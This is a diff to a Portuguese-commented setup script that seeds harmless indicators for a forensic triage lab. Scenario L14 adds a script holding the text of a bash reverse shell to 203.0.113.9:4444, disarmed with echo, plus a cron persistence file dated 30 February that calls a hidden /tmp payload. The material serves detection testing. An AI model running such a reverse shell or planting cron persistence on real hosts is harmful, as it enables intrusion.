@@ -156,5 +156,22 @@ fi
 printf '<?php /* TRIAGEM-LAB cenario L13 */ echo "inofensivo"; ?>\n' > /var/www/html/triagem-lab.php
 ok "L13 script /var/www/html/triagem-lab.php"
 
+# L14. Cron que chama um script de nome inocente e um arquivo de pasta temporária (T1053.003).
+# A linha do agendamento não tem nada de suspeito; o conteúdo do script, sim. O horário é
+# 30 de fevereiro, que não existe: o cron nunca executa. O script só imprime um texto.
+cat > /usr/local/bin/triagem-lab-atualiza.sh <<'EOF'
+#!/bin/sh
+# TRIAGEM-LAB cenario L14: a linha abaixo so imprime o texto de um shell reverso.
+echo "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1" > /dev/null
+EOF
+chmod 755 /usr/local/bin/triagem-lab-atualiza.sh
+cat > /etc/cron.d/triagem-lab-script <<'EOF'
+# TRIAGEM-LAB: cenário L14 (cron que chama script)
+0 0 30 2 * root /usr/local/bin/triagem-lab-atualiza.sh >/dev/null 2>&1
+0 0 30 2 * root sh /tmp/.triagem-lab/payload.sh
+EOF
+chmod 644 /etc/cron.d/triagem-lab-script
+ok "L14 cron /etc/cron.d/triagem-lab-script chama /usr/local/bin/triagem-lab-atualiza.sh"
+
 echo
 echo "Pronto. Agora rode a coleta (perfil completo) e depois: python3 lab/conferir.py <coleta.zip>"
